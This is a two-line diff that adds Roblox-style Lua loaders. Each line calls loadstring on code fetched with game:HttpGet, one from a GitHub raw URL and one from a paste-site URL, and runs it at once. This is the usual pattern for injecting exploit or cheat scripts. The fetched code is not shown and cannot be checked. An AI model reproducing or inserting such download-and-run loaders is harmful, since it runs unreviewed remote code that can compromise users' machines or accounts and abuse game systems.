@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/taihei556/yawa/refs/heads/main/nyorski"))()
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/DPN9uRLS3HswfMwX/raw", true))()
